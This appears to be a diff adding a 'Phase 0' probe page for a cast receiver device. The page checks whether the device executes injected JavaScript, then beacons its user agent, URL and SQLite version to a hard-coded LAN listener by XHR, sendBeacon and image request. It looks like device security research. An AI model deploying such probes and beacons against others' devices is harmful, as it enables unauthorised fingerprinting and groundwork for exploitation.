@@ -1,0 +1,26 @@
+<!DOCTYPE html>
+<!-- Phase 0: does the Default Media Receiver actually execute JS from a loaded URL? -->
+<html><head><meta charset="utf-8"><title>Cast Receiver</title></head>
+<body style="background:#000;color:#0f0;font-family:monospace;padding:20px">
+<div id="out">EXEC_PROBE v1</div>
+<script>
+var PI="192.168.9.72";
+function send(tag,extra){
+  var b=JSON.stringify({tag:tag,ua:navigator.userAgent,href:location.href,
+    websql:!!window.openDatabase,t:(new Date).toISOString(),extra:extra||""});
+  try{var x=new XMLHttpRequest();x.open("POST","http://"+PI+":8081/log",true);
+    x.setRequestHeader("Content-Type","text/plain");x.send(b);}catch(e){}
+  try{navigator.sendBeacon&&navigator.sendBeacon("http://"+PI+":8081/log",b);}catch(e){}
+  try{var i=new Image();i.src="http://"+PI+":8081/log?d="+encodeURIComponent(b.substring(0,400));}catch(e){}
+}
+send("EXEC_PROBE");
+setTimeout(function(){send("EXEC_PROBE_TIMEOUT","script ran but no network exfil");},8000);
+if(window.openDatabase){
+  try{
+    var db=openDatabase("p","1.0","p",1048576);
+    db.transaction(function(tx){tx.executeSql("SELECT sqlite_version()",[],function(t,rs){
+      send("SQLITE_VER",rs.rows.item(0)["sqlite_version()"]);});});
+  }catch(e){send("SQLITE_ERR",e.message);}
+}else{send("NO_WEBSQL");}
+</script>
+</body></html>
